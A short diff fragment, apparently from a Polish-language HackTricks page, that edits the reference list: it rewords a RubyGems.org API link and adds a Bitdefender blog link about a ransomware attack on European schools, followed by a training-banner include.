-- [14] [API RubyGems.org – metody gem i webhook](https://guides.rubygems.org/rubygems-org-api/)
+- [14] [API RubyGems.org – metody gemów i webhooków](https://guides.rubygems.org/rubygems-org-api/)
+- [15] [Bitdefender – atak 3AM na europejskie szkoły](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
 
 {{#include ../banners/hacktricks-training.md}}
